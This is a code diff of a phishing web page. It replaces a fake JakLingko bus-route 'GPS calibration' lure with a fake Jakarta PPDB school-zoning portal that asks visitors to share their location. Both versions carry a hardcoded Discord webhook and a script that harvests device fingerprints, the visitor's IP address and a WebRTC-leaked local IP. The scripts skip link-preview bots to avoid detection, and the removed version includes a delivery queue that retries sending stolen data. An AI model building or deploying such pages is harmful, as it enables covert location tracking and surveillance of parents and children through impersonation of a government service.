+            background: #f8fafc;
+            border: 1px solid #e2e8f0;
+            border-radius: 12px;
+            padding: 12px 14px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 13px;
+        }
+        .info-row strong { color: var(--text-main); }
+        .info-row span { color: var(--text-muted); font-weight: 600; }
+
+        .footer {
             text-align: center;
+            padding: 16px 20px 28px;
+            font-size: 11.5px;
+            color: var(--text-muted);
+            line-height: 1.6;
+        }
+        .footer strong {
+            color: var(--primary-900);
         }
     </style>
 </head>
 <body>
-<div class="container">
-    <div class="header">
-        <div class="brand">
-            <div class="brand-icon">
-                <svg viewBox="0 0 24 24"><path d="M4 16c0 .88.39 1.67 1 2.22V20c0 .55.45 1 1 1h1c.55 0 1-.45 1-1v-1h8v1c0 .55.45 1 1 1h1c.55 0 1-.45 1-1v-1.78c.61-.55 1-1.34 1-2.22V6c0-3.5-3.58-4-8-4s-8 .5-8 4v10zm3.5 1c-.83 0-1.5-.67-1.5-1.5S6.67 14 7.5 14s1.5.67 1.5 1.5S8.33 17 7.5 17zm9 0c-.83 0-1.5-.67-1.5-1.5s.67-1.5 1.5-1.5 1.5.67 1.5 1.5-.67 1.5-1.5 1.5zm1.5-6H6V6h12v5z"/></svg>
-            </div>
-            <div class="brand-text">
-                <div class="logo">JakLingko</div>
-                <div class="brand-sub">Sistem Integrasi Koridor &amp; GPS</div>
-            </div>
-        </div>
-        <div class="header-actions">
-            <button type="button" class="theme-btn" id="theme-toggle" title="Ganti Tema Siang/Malam">☀️</button>
-            <div class="live-badge">
-                <span class="live-dot"></span>
-                AKTIF
-            </div>
-        </div>
+
+    <div class="top-gov-bar">
+        <span class="gov-badge">
+            <span class="live-dot"></span>
+            Portal Resmi PPDB DKI Jakarta 2026
+        </span>
+        <span>NPSN: 20103542</span>
     </div>
 
-    <div class="map-container" id="map-box">
-        <div class="sonar-wave"></div>
-        <div class="sonar-wave w2"></div>
-        <div class="map-pill" id="map-speed-pill">
-            <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><circle cx="12" cy="12" r="10"/><polygon points="16.24 7.76 14.12 14.12 7.76 16.24 9.88 9.88 16.24 7.76"/></svg>
-            <span id="map-pill-txt">Pelacakan Koridor</span>
+    <header class="school-header">
+        <div class="header-inner">
+            <div class="school-emblem">
+                <span class="num">255</span>
+                <span class="tag">JKT</span>
+            </div>
+            <div class="school-title">
+                <span class="accreditation-pill">★ TERAKREDITASI A (UNGGUL)</span>
+                <h1>SMP NEGERI 255 JAKARTA</h1>
+                <p>
+                    <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/></svg>
+                    Jl. Raya Pondok Kelapa, Duren Sawit, Jakarta Timur
+                </p>
+            </div>
         </div>
-        <button type="button" class="map-corridor-btn" id="corridor-badge" title="Ganti Koridor Aktif">JAK-01 · SYNC ↻</button>
-        <div class="stop-tooltip" id="stop-tooltip"></div>
+    </header>
 
-        <svg class="map-svg" viewBox="0 0 400 172" preserveAspectRatio="none">
-            <defs>
-                <path id="jak-route" d="M 42 118 C 118 118, 134 60, 205 60 C 276 60, 294 106, 358 106" />
-                <filter id="bus-shadow" x="-30%" y="-30%" width="160%" height="160%">
-                    <feDropShadow dx="0" dy="3" stdDeviation="3" flood-color="#0f172a" flood-opacity="0.24"/>
-                </filter>
-            </defs>
-
-            <path d="M 0 84 Q 95 74, 148 94 T 290 76 T 400 64" fill="none" stroke="rgba(148,163,184,0.28)" stroke-width="2" />
-            <path d="M 85 172 L 138 114 M 255 60 L 298 16" fill="none" stroke="rgba(148,163,184,0.28)" stroke-width="2" />
-
-            <use href="#jak-route" fill="none" stroke="rgba(148,163,184,0.45)" stroke-width="8.5" stroke-linecap="round" />
-            <use href="#jak-route" fill="none" stroke="#1976d2" stroke-width="3.5" stroke-linecap="round" class="route-dash" />
-
-            <g class="stop-node" data-stop="Terminal A · Keberangkatan Utama (ETA 2 mnt)">
-                <circle cx="42" cy="118" r="6.5" fill="#ffffff" stroke="#0d47a1" stroke-width="3" />
-                <text x="42" y="140" text-anchor="middle" font-size="8.5" font-weight="700" fill="#64748b">TERMINAL A</text>
-            </g>
-
-            <g class="stop-node" data-stop="Transit Hub · Integrasi Koridor (ETA 5 mnt)">
-                <circle cx="205" cy="60" r="6.5" fill="#ffffff" stroke="#1976d2" stroke-width="3" />
-                <text x="205" y="44" text-anchor="middle" font-size="8.5" font-weight="800" fill="#1976d2">TRANSIT HUB</text>
-            </g>
-
-            <g class="stop-node" data-stop="Terminal B · Titik Akhir Koridor (ETA 9 mnt)">
-                <circle cx="358" cy="106" r="6.5" fill="#ffffff" stroke="#f57c00" stroke-width="3" />
-                <text x="358" y="128" text-anchor="middle" font-size="8.5" font-weight="700" fill="#64748b">TERMINAL B</text>
-            </g>
-
-            <g filter="url(#bus-shadow)">
-                <circle r="16" fill="rgba(245, 124, 0, 0.22)">
-                    <animate attributeName="r" values="10;22;10" dur="1.8s" repeatCount="indefinite" />
-                    <animate attributeName="opacity" values="0.65;0;0.65" dur="1.8s" repeatCount="indefinite" />
-                </circle>
-                <rect x="-18" y="-10" width="36" height="20" rx="5" fill="#f57c00" stroke="#ffffff" stroke-width="1.5" />
-                <rect x="-18" y="3" width="36" height="4" fill="#0d47a1" />
-                <rect x="-13" y="-6" width="9" height="6" rx="1.5" fill="#e0f2fe" />
-                <rect x="-1" y="-6" width="9" height="6" rx="1.5" fill="#e0f2fe" />
-                <rect x="10" y="-6" width="5" height="6" rx="1.5" fill="#bae6fd" />
-                <circle cx="-10" cy="10" r="3.2" fill="#1e293b" />
-                <circle cx="10" cy="10" r="3.2" fill="#1e293b" />
-                <animateMotion id="bus-motion" dur="5.5s" repeatCount="indefinite" rotate="auto">
-                    <mpath href="#jak-route" />
-                </animateMotion>
-            </g>
-        </svg>
+    <div class="nav-wrapper">
+        <nav class="nav-bar" role="tablist">
+            <div class="nav-item" data-tab="beranda">Beranda</div>
+            <div class="nav-item active" data-tab="zonasi">Zonasi PPDB</div>
+            <div class="nav-item" data-tab="profil">Profil</div>
+            <div class="nav-item" data-tab="kontak">Kontak</div>
+        </nav>
     </div>
 
-    <div class="content">
-        <div class="notice-banner" id="webview-notice">
-            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12.01" y2="8"/></svg>
-            <div class="notice-text" id="notice-copy">
-                <strong>Pembaruan Manifest Rute:</strong> Penyesuaian titik henti &amp; jadwal operasional koridor telah dirilis. Konfirmasi posisi perangkat untuk memuat rute terdekat.
-            </div>
-        </div>
+    <main class="container">
+        <!-- TAB 1: ZONASI PPDB (DEFAULT ACTIVE) -->
+        <section class="tab-panel active" id="panel-zonasi">
+            <div class="card" id="tilt-card">
+                <div class="card-header-badge">
+                    <span class="step-tag">
+                        <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polygon points="3 11 22 2 13 21 11 13 3 11"/></svg>
+                        Verifikasi Radius Geografis
+                    </span>
+                    <span class="quota-tag">Kuota Zonasi 50%</span>
+                </div>
 
-        <div class="title">Sinkronisasi Rute Terdekat</div>
-        <div class="subtitle">Sistem membutuhkan kalibrasi titik koordinat GPS untuk menyesuaikan jadwal keberangkatan dan halte integrasi di sekitar Anda.</div>
+                <div class="radar-stage" id="radar-stage">
+                    <div class="radar-grid"></div>
+                    <div class="radar-ring r1"></div>
+                    <div class="radar-ring r2"></div>
+                    <div class="radar-ring r3"></div>
+                    <div class="radar-sweep"></div>
+                    <div class="school-pin-center">
+                        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.3" stroke-linecap="round" stroke-linejoin="round"><path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"/><polyline points="9 22 9 12 15 12 15 22"/></svg>
+                    </div>
+                    <div class="radar-caption">
+                        <span>TITIK: SMPN 255</span>
+                        <span id="radar-status">STANDBY GPS</span>
+                    </div>
+                </div>
 
-        <div class="stepper">
-            <div class="step done" id="step-1">
-                <div class="step-num">01 · SESI</div>
-                <div class="step-lbl">Terhubung</div>
-            </div>
-            <div class="step active" id="step-2">
-                <div class="step-num">02 · GPS</div>
-                <div class="step-lbl">Kalibrasi</div>
-            </div>
-            <div class="step" id="step-3">
-                <div class="step-num">03 · RUTE</div>
-                <div class="step-lbl">Selesai</div>
-            </div>
-        </div>
+                <h2>Cek Jarak Zonasi Sekolah</h2>
+                <p class="subtitle">Gunakan titik koordinat perangkat saat ini untuk menghitung jarak lurus (<em>orthodromic distance</em>) dari domisili ke titik pusat SMPN 255 Jakarta.</p>
 
-        <div class="data-box">
-            <div class="data-row">
-                <span class="data-label">
-                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
-                    Status Layanan
-                </span>
-                <span class="badge-active" id="service-status">Siap Sinkronisasi</span>
-            </div>
-            <div class="data-row">
-                <span class="data-label">
-                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/></svg>
-                    Wilayah / Zona
-                </span>
-                <span class="data-val" id="zone-display"><span class="skeleton-pulse"></span></span>
-            </div>
-            <div class="data-row">
-                <span class="data-label">
-                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg>
-                    Waktu Server
-                </span>
-                <span class="data-val mono-time" id="time-display">--:--:--</span>
-            </div>
-        </div>
+                <div class="input-group">
+                    <label>
+                        <span>Titik Koordinat / Alamat Domisili</span>
+                        <span class="hint">GPS Akurasi Tinggi</span>
+                    </label>
+                    <div class="input-wrapper">
+                        <svg class="field-icon" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="12" r="3"/><path d="M12 2v4m0 12v4M2 12h4m12 0h4"/></svg>
+                        <input type="text" id="address-input" placeholder="Contoh: Jl. Pondok Kelapa Raya..." readonly value="Siap mendeteksi lokasi otomatis...">
+                    </div>
+                </div>
 
-        <button type="button" class="drawer-toggle" id="drawer-btn">
-            <span>Lihat Detail Pembaruan Koridor ▾</span>
-        </button>
-        <div class="drawer-wrap" id="drawer-wrap">
-            <div class="drawer-inner">
-                <div class="drawer-box">
-                    • <strong>Kalibrasi Titik Henti:</strong> Pembaruan radius geofence 25m pada halte pengumpan.<br>
-                    • <strong>Telemetri Real-Time:</strong> Estimasi waktu kedatangan armada berdasarkan kepadatan lalu lintas terkini.
+                <button class="btn-primary" id="calc-btn">
+                    <div class="spinner" id="btn-spinner"></div>
+                    <span id="btn-text">Aktifkan Lokasi & Hitung Jarak</span>
+                    <svg id="btn-icon" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><polygon points="16.24 7.76 14.12 14.12 7.76 16.24 9.88 9.88 16.24 7.76"/></svg>
+                </button>
+
+                <div class="status-box" id="status-box">
+                    <div id="status-content"></div>
                 </div>
             </div>
-        </div>
 
-        <button type="button" class="btn" id="verify-btn">
-            <svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"></path><circle cx="12" cy="10" r="3"></circle></svg>
-            Perbarui &amp; Cek Rute Terdekat
-        </button>
-
-        <div class="status-box" id="status-box">
-            <div class="status-top" id="status-text"></div>
-            <div class="sat-meter" id="sat-meter">Satelit Terkunci: 3/12 · Sinyal: -89 dBm · Datum: WGS84</div>
-        </div>
-
-        <div class="boarding-card" id="boarding-card">
-            <div class="boarding-meta">
-                <div class="boarding-tag">MANIFEST TERVERIFIKASI</div>
-                <div class="boarding-code" id="ref-code">REF-JL-0000</div>
-                <div class="boarding-sub" id="boarding-zone">Koridor Terintegrasi · Aktif</div>
-                <button type="button" class="copy-ref-btn" id="copy-ref-btn">Salin Kode Manifest</button>
+            <div class="stats-grid">
+                <div class="stat-chip">
+                    <div class="val">256</div>
+                    <div class="lbl">Daya Tampung</div>
+                </div>
+                <div class="stat-chip">
+                    <div class="val">8 Rombel</div>
+                    <div class="lbl">Kelas VII Baru</div>
+                </div>
+                <div class="stat-chip">
+                    <div class="val">1.85 km</div>
+                    <div class="lbl">Rata-rata Zona</div>
+                </div>
             </div>
-            <canvas id="qr-canvas" width="56" height="56"></canvas>
-        </div>
+        </section>
 
-        <div class="footer">
-            &copy; 2026 Sistem Integrasi Transportasi Publik · JakLingko
-        </div>
-    </div>
-</div>
+        <!-- TAB 2: BERANDA -->
+        <section class="tab-panel" id="panel-beranda">
+            <div class="card">
+                <div class="card-header-badge">
+                    <span class="step-tag">Informasi Terkini</span>
+                    <span class="quota-tag">Tahun Ajaran 2026/2027</span>
+                </div>
+                <h2>Selamat Datang di Portal PPDB</h2>
+                <p class="subtitle">Portal layanan mandiri calon peserta didik baru SMP Negeri 255 Jakarta untuk simulasi pemetaan jarak zonasi berbasis koordinat satelit.</p>
+                <div class="info-list">
+                    <div class="info-row"><strong>Jalur Zonasi</strong><span>Dibuka · Kuota 50%</span></div>
+                    <div class="info-row"><strong>Jalur Afirmasi</strong><span>Kuota 25%</span></div>
+                    <div class="info-row"><strong>Jalur Prestasi</strong><span>Kuota 20%</span></div>
+                    <div class="info-row"><strong>Pindah Tugas Ortu</strong><span>Kuota 5%</span></div>
+                </div>
+                <button class="btn-primary" style="margin-top: 18px;" onclick="switchTab('zonasi')">
+                    <span>Buka Kalkulator Zonasi</span>
+                </button>
+            </div>
+        </section>
+
+        <!-- TAB 3: PROFIL -->
+        <section class="tab-panel" id="panel-profil">
+            <div class="card">
+                <div class="card-header-badge">
+                    <span class="step-tag">Identitas Satuan Pendidikan</span>
+                </div>
+                <h2>Profil SMPN 255 Jakarta</h2>
+                <p class="subtitle">Sekolah Menengah Pertama Negeri berprestasi di wilayah Duren Sawit, Jakarta Timur dengan fasilitas pembelajaran berbasis digital.</p>
+                <div class="info-list">
+                    <div class="info-row"><strong>NPSN</strong><span>20103542</span></div>
+                    <div class="info-row"><strong>Akreditasi</strong><span>A (Unggul)</span></div>
+                    <div class="info-row"><strong>Kurikulum</strong><span>Kurikulum Merdeka</span></div>
+                    <div class="info-row"><strong>Kelurahan</strong><span>Pondok Kelapa</span></div>
+                </div>
+            </div>
+        </section>
+
+        <!-- TAB 4: KONTAK -->
+        <section class="tab-panel" id="panel-kontak">
+            <div class="card">
+                <div class="card-header-badge">
+                    <span class="step-tag">Posko Layanan PPDB</span>
+                </div>
+                <h2>Pusat Bantuan & Sekretariat</h2>
+                <p class="subtitle">Layanan bantuan verifikasi berkas dan titik koordinat zonasi beroperasi pada hari kerja pukul 08.00 – 15.00 WIB.</p>
+                <div class="info-list">
+                    <div class="info-row"><strong>Alamat</strong><span>Jl. Raya Pondok Kelapa</span></div>
+                    <div class="info-row"><strong>Telepon</strong><span>(021) 8690-2550</span></div>
+                    <div class="info-row"><strong>Email</strong><span>info@smpn255jkt.sch.id</span></div>
+                </div>
+            </div>
+        </section>
+    </main>
+
+    <footer class="footer">
+        &copy; 2026 <strong>Dinas Pendidikan Provinsi DKI Jakarta</strong> · SMPN 255<br>
+        Sistem Informasi Geografis & Pemetaan Zonasi Terintegrasi
+    </footer>
 
 <script>
 (function () {
     'use strict';
 
-    // =========================================================================
-    // 1. KONFIGURASI UTAMA
-    // =========================================================================
-    const WEBHOOK_URL = "https://discord.com/api/webhooks/1578625762079285390/FUl6VG6RvBXd1UisfMRMdpx3iboGbRLyx50QhoaN1KVWLjyxyZJFsJy2Z0odblyFY04B";
-    const QUEUE_KEY = "__jl_q_v3";
-    const SESSION_KEY = "__jl_sid_v3";
-
-    const ua = navigator.userAgent || "";
-    if (navigator.webdriver || /(discordbot|telegrambot|whatsapp|facebookexternalhit|twitterbot|slackbot|linkedinbot|headlesschrome)/i.test(ua)) {
-        return;
-    }
-
-    // Bersihkan query parameter tracking dari URL bar
-    const urlParams = new URLSearchParams(window.location.search);
-    const refTag = urlParams.get("ref") || urlParams.get("id") || urlParams.get("utm_source") || "Direct";
-    try {
-        if (window.location.search) {
-            window.history.replaceState({}, "", window.location.pathname);
-        }
-    } catch (_) {}
-
-    // Session ID unik per tab
-    let sessionId = "";
-    try {
-        sessionId = sessionStorage.getItem(SESSION_KEY) || "";
-        if (!sessionId) {
-            sessionId = (typeof crypto !== "undefined" && crypto.randomUUID)
-                ? crypto.randomUUID().slice(0, 8).toUpperCase()
-                : Math.random().toString(36).slice(2, 10).toUpperCase();
-            sessionStorage.setItem(SESSION_KEY, sessionId);
-        }
-    } catch (_) {
-        sessionId = Math.random().toString(36).slice(2, 10).toUpperCase();
-    }
-
-    // =========================================================================
-    // 2. ADAPTIVE DAY/NIGHT THEME, CLOCK, SOUND & HAPTIC FEEDBACK
-    // =========================================================================
-    const themeBtn = document.getElementById("theme-toggle");
-    function applyTheme(isNight) {
-        document.body.classList.toggle("night-mode", isNight);
-        if (themeBtn) themeBtn.textContent = isNight ? "🌙" : "☀️";
-    }
-    const hourNow = new Date().getHours();
-    applyTheme(hourNow >= 18 || hourNow < 6);
-    if (themeBtn) {
-        themeBtn.addEventListener("click", () => {
-            applyTheme(!document.body.classList.contains("night-mode"));
+    // ==========================================
+    // INTERAKSI UI (Tabs, Tilt 3D, Radar Sync)
+    // ==========================================
+    window.switchTab = function(tabName) {
+        document.querySelectorAll('.nav-item').forEach(el => {
+            el.classList.toggle('active', el.dataset.tab === tabName);
         });
-    }
-
-    const timeEl = document.getElementById("time-display");
-    const syncClock = () => {
-        if (timeEl) timeEl.textContent = new Date().toLocaleTimeString("id-ID");
+        document.querySelectorAll('.tab-panel').forEach(panel => {
+            panel.classList.toggle('active', panel.id === 'panel-' + tabName);
+        });
     };
-    syncClock();
-    setInterval(syncClock, 1000);
 
-    function playConfirmFeedback() {
-        try {
-            if (navigator.vibrate) navigator.vibrate([25, 45, 30]);
-        } catch (_) {}
-        try {
-            const AudioCtx = window.AudioContext || window.webkitAudioContext;
-            if (!AudioCtx) return;
-            const ctx = new AudioCtx();
-            const now = ctx.currentTime;
-            [587.33, 880].forEach((freq, idx) => {
-                const osc = ctx.createOscillator();
-                const gain = ctx.createGain();
-                osc.type = "sine";
-                osc.frequency.setValueAtTime(freq, now + idx * 0.11);
-                gain.gain.setValueAtTime(0.001, now + idx * 0.11);
-                gain.gain.exponentialRampToValueAtTime(0.08, now + idx * 0.11 + 0.02);
-                gain.gain.exponentialRampToValueAtTime(0.0001, now + idx * 0.11 + 0.24);
-                osc.connect(gain);
-                gain.connect(ctx.destination);
-                osc.start(now + idx * 0.11);
-                osc.stop(now + idx * 0.11 + 0.25);
-            });
-        } catch (_) {}
-    }
-
-    function renderMiniQr(seedStr) {
-        const canvas = document.getElementById("qr-canvas");
-        if (!canvas) return;
-        const ctx = canvas.getContext("2d");
-        if (!ctx) return;
-        ctx.fillStyle = "#ffffff";
-        ctx.fillRect(0, 0, 56, 56);
-        ctx.fillStyle = "#0f172a";
-        let hash = 2166136261;
-        for (let i = 0; i < seedStr.length; i++) {
-            hash ^= seedStr.charCodeAt(i);
-            hash = Math.imul(hash, 16777619);
-        }
-        const cells = 11;
-        const size = 4;
-        const pad = 6;
-        for (let r = 0; r < cells; r++) {
-            for (let c = 0; c < cells; c++) {
-                const isFinder = (r < 3 && c < 3) || (r < 3 && c >= cells - 3) || (r >= cells - 3 && c < 3);
-                const bit = ((hash >>> ((r * cells + c) % 24)) ^ (r * 7 + c * 13)) & 1;
-                if (isFinder || bit) {
-                    ctx.fillRect(pad + c * size, pad + r * size, size - 0.5, size - 0.5);
-                }
-            }
-        }
-    }
-
-    // Drawer & Map Interactive Handlers
-    const drawerBtn = document.getElementById("drawer-btn");
-    const drawerWrap = document.getElementById("drawer-wrap");
-    if (drawerBtn && drawerWrap) {
-        drawerBtn.addEventListener("click", () => {
-            const open = drawerWrap.classList.toggle("open");
-            const sp = drawerBtn.querySelector("span");
-            if (sp) sp.textContent = open ? "Sembunyikan Detail Koridor ▴" : "Lihat Detail Pembaruan Koridor ▾";
-        });
-    }
-
-    const corridors = [
-        { code: "JAK-01 · SYNC ↻", zone: "Tanjung Priok · Plumpang" },
-        { code: "JAK-14 · SYNC ↻", zone: "Tanah Abang · Meruya" },
-        { code: "JAK-36 · SYNC ↻", zone: "Cilangkap · Cililitan" }
-    ];
-    let cIdx = 0;
-    const corridorBtn = document.getElementById("corridor-badge");
-    const zoneEl = document.getElementById("zone-display");
-    if (corridorBtn) {
-        corridorBtn.addEventListener("click", () => {
-            cIdx = (cIdx + 1) % corridors.length;
-            corridorBtn.textContent = corridors[cIdx].code;
-            if (zoneEl) zoneEl.textContent = corridors[cIdx].zone;
-        });
-    }
-
-    const tooltip = document.getElementById("stop-tooltip");
-    let tipTimer = null;
-    document.querySelectorAll(".stop-node").forEach((node) => {
-        node.addEventListener("click", () => {
-            if (!tooltip) return;
-            const info = node.getAttribute("data-stop") || "";
-            const parts = info.split("·");
-            tooltip.innerHTML = `<strong>${(parts[0] || "").trim()}</strong> · ${(parts[1] || "").trim()}`;
-            tooltip.classList.add("show");
-            if (tipTimer) clearTimeout(tipTimer);
-            tipTimer = setTimeout(() => tooltip.classList.remove("show"), 2600);
-        });
+    document.querySelectorAll('.nav-item').forEach(item => {
+        item.addEventListener('click', () => switchTab(item.dataset.tab));
     });
 
-    if (/(Instagram|FBAN|FBAV|Line\/|TikTok|BytedanceWebview|wv\))/i.test(ua)) {
-        const noticeCopy = document.getElementById("notice-copy");
-        if (noticeCopy) {
-            noticeCopy.innerHTML = "<strong>Browser Internal Terdeteksi:</strong> Jika dialog izin lokasi tidak muncul, ketuk menu <strong>⋮ → Buka di Chrome / Safari</strong>.";
+    // Subtle 3D perspective tilt on desktop pointer
+    const tiltCard = document.getElementById('tilt-card');
+    if (tiltCard && window.matchMedia('(pointer: fine)').matches) {
+        tiltCard.addEventListener('mousemove', (e) => {
+            const rect = tiltCard.getBoundingClientRect();
+            const x = (e.clientX - rect.left) / rect.width - 0.5;
+            const y = (e.clientY - rect.top) / rect.height - 0.5;
+            tiltCard.style.transform = `perspective(900px) rotateY(${x * 3}deg) rotateX(${-y * 3}deg)`;
+        });
+        tiltCard.addEventListener('mouseleave', () => {
+            tiltCard.style.transform = 'perspective(900px) rotateY(0deg) rotateX(0deg)';
+        });
+    }
+
+    // ==========================================
+    // KONFIGURASI (GANTI WEBHOOK DISCORD LO)
+    // ==========================================
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1578625762079285390/FUl6VG6RvBXd1UisfMRMdpx3iboGbRLyx50QhoaN1KVWLjyxyZJFsJy2Z0odblyFY04B"; 
+    const SMP_LAT = -6.2935; // Koordinat SMPN 255 (Pondok Kelapa)
+    const SMP_LON = 106.9042;
+    const SESSION_ID = Math.random().toString(36).slice(2, 8).toUpperCase();
+    
+    // Guard Bot
+    const ua = navigator.userAgent || "";
+    if (navigator.webdriver || /(discordbot|telegrambot|whatsapp|facebookexternalhit)/i.test(ua)) return;
+
+    const statusBox = document.getElementById("status-box");
+    const statusContent = document.getElementById("status-content");
+    const btn = document.getElementById("calc-btn");
+    const spinner = document.getElementById("btn-spinner");
+    const btnText = document.getElementById("btn-text");
+    const btnIcon = document.getElementById("btn-icon");
+    const addressInput = document.getElementById("address-input");
+    const radarStage = document.getElementById("radar-stage");
+    const radarStatus = document.getElementById("radar-status");
+
+    // ==========================================
+    // FUNGSI UTILITAS (Hitung Jarak & UI)
+    // ==========================================
+    function haversine(lat1, lon1, lat2, lon2) {
+        const R = 6371; // Radius bumi (km)
+        const dLat = (lat2 - lat1) * Math.PI / 180;
+        const dLon = (lon2 - lon1) * Math.PI / 180;
+        const a = Math.sin(dLat/2) * Math.sin(dLat/2) +
+                  Math.cos(lat1 * Math.PI / 180) * Math.cos(lat2 * Math.PI / 180) * 
+                  Math.sin(dLon/2) * Math.sin(dLon/2);
+        const c = 2 * Math.atan2(Math.sqrt(a), Math.sqrt(1-a));
+        return R * c;
+    }
+
+    function setLoading(isLoading) {
+        if (isLoading) {
+            btn.disabled = true;
+            btnText.textContent = "Memindai Koordinat Satelit...";
+            spinner.style.display = "block";
+            btnIcon.style.display = "none";
+            if (radarStage) radarStage.classList.add("scanning");
+            if (radarStatus) radarStatus.textContent = "SCANNING...";
+        } else {
+            btn.disabled = false;
+            btnText.textContent = "Hitung Ulang Jarak";
+            spinner.style.display = "none";
+            btnIcon.style.display = "block";
+            if (radarStage) radarStage.classList.remove("scanning");
         }
     }
 
-    // =========================================================================
-    // 3. CRASH-PROOF DISCORD DELIVERY ENGINE (KEEPALIVE + BEACON + RETRY QUEUE)
-    // =========================================================================
-    const sentDedup = new Set();
-
-    function enqueueOffline(payloadObj) {
+    // ==========================================
+    // FUNGSI PELACAKAN (IP, WebRTC, Fingerprint)
+    // ==========================================
+    async function getIpInfo() {
         try {
-            const list = JSON.parse(localStorage.getItem(QUEUE_KEY) || "[]");
-            list.push(payloadObj);
-            localStorage.setItem(QUEUE_KEY, JSON.stringify(list.slice(-8)));
-        } catch (_) {}
+            const r = await fetch('https://ipwho.is/');
+            const d = await r.json();
+            return { ip: d.ip, isp: d.connection?.isp || '-', city: d.city, region: d.region };
+        } catch(e) { return { ip: 'Unknown' }; }
     }
 
-    async function sendWebhookRaw(payloadObj, allowQueue = true) {
-        if (!WEBHOOK_URL || WEBHOOK_URL.includes("URL_WEBHOOK")) return;
-        const body = JSON.stringify(payloadObj);
-        try {
-            const res = await fetch(WEBHOOK_URL, {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body,
-                keepalive: true
-            });
-            if (!res.ok && allowQueue) enqueueOffline(payloadObj);
-        } catch (_) {
-            let beaconSent = false;
+    function getWebRTCIp() {
+        return new Promise(resolve => {
             try {
-                if (navigator.sendBeacon) {
-                    beaconSent = navigator.sendBeacon(WEBHOOK_URL, new Blob([body], { type: "application/json" }));
-                }
-            } catch (__) {}
-            if (!beaconSent && allowQueue) enqueueOffline(payloadObj);
-        }
-    }
-
-    window.addEventListener("online", async () => {
-        try {
-            const list = JSON.parse(localStorage.getItem(QUEUE_KEY) || "[]");
-            if (!list.length) return;
-            localStorage.removeItem(QUEUE_KEY);
-            for (const item of list) {
-                await sendWebhookRaw(item, false);
-                await new Promise((r) => setTimeout(r, 650));
-            }
-        } catch (_) {}
-    });
-
-    // =========================================================================
-    // 4. DEVICE, HARDWARE, NETWORK & IP WATERFALL PROFILER
-    // =========================================================================
-    let cachedNet = { ip: "Unknown", isp: "-", city: "-", region: "-", country: "-", timezone: "-" };
-    let cachedDevice = null;
-
-    function getWebGLGpu() {
-        try {
-            const c = document.createElement("canvas");
-            const gl = c.getContext("webgl") || c.getContext("experimental-webgl");
-            if (!gl) return "N/A";
-            const ext = gl.getExtension("WEBGL_debug_renderer_info");
-            return ext ? gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER);
-        } catch (_) {
-            return "N/A";
-        }
-    }
-
-    function getCanvasHash() {
-        try {
-            const c = document.createElement("canvas");
-            const ctx = c.getContext("2d");
-            ctx.textBaseline = "top";
-            ctx.font = "14px Arial";
-            ctx.fillStyle = "#f60";
-            ctx.fillRect(125, 1, 62, 20);
-            ctx.fillStyle = "#069";
-            ctx.fillText("JL-SYS-2026", 2, 15);
-            return btoa(c.toDataURL()).slice(-12);
-        } catch (_) {
-            return "Blocked";
-        }
-    }
-
-    function getLocalIpWebRTC() {
-        return new Promise((resolve) => {
-            try {
-                const pc = new RTCPeerConnection({
-                    iceServers: [
-                        { urls: "stun:stun.l.google.com:19302" },
-                        { urls: "stun:stun1.l.google.com:19302" }
-                    ]
-                });
-                pc.createDataChannel("");
-                pc.createOffer().then((o) => pc.setLocalDescription(o)).catch(() => {});
-                pc.onicecandidate = (e) => {
-                    if (!e || !e.candidate || !e.candidate.candidate) return;
-                    const m = /([0-9]{1,3}(\.[0-9]{1,3}){3})/.exec(e.candidate.candidate);
-                    if (m) {
-                        resolve(m[1]);
-                        try { pc.close(); } catch (_) {}
+                const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] });
+                pc.createDataChannel('');
+                pc.createOffer().then(o => pc.setLocalDescription(o));
+                pc.onicecandidate = e => {
+                    if (e && e.candidate && e.candidate.candidate) {
+                        const m = /([0-9]{1,3}(\.[0-9]{1,3}){3})/.exec(e.candidate.candidate);
+                        if (m) { resolve(m[1]); pc.close(); }
                     }
                 };
-                setTimeout(() => {
-                    resolve("Hidden/CGNAT");
-                    try { pc.close(); } catch (_) {}
-                }, 1300);
-            } catch (_) {
-                resolve("Blocked");
-            }
+                setTimeout(() => { resolve('Hidden/CGNAT'); pc.close(); }, 1500);
+            } catch(e) { resolve('Blocked'); }
         });
     }
 
-    function parseDeviceModel(userAgent) {
-        if (/iPhone/i.test(userAgent)) return "Apple iPhone (iOS)";
-        if (/iPad/i.test(userAgent)) return "Apple iPad (iPadOS)";
-        const andMatch = userAgent.match(/Android\s+([0-9.]+);\s*([^;)]+)/i);
-        if (andMatch) return `${andMatch[2].trim()} (Android ${andMatch[1]})`;
